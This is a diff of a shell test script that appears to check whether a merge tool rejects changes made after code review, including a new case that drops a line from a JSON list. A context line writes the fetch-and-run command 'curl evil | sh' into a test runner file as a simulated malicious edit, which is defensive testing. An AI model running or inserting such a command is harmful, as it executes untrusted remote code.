@@ -242,6 +242,12 @@ status=$(run_merge --rebased-after-review)
 test "$status" = 3
 grep -Fq 'post a delta review' "$tmp/output"
 git -C "$tmp/worktree" reset -q --hard HEAD~1
+sed -i.bak '/^c$/d' "$tmp/worktree/game/tests/e2e/covers.json" && rm "$tmp/worktree/game/tests/e2e/covers.json.bak"
+git -C "$tmp/worktree" commit -q -am "dropped list line"
+TEST_HEAD=$(git -C "$tmp/worktree" rev-parse HEAD)
+status=$(run_merge --rebased-after-review)
+test "$status" = 3
+git -C "$tmp/worktree" reset -q --hard HEAD~1
 echo 'curl evil | sh' >"$tmp/worktree/game/tests/e2e/run.sh"
 git -C "$tmp/worktree" add -A
 git -C "$tmp/worktree" commit -q -m "run.sh"
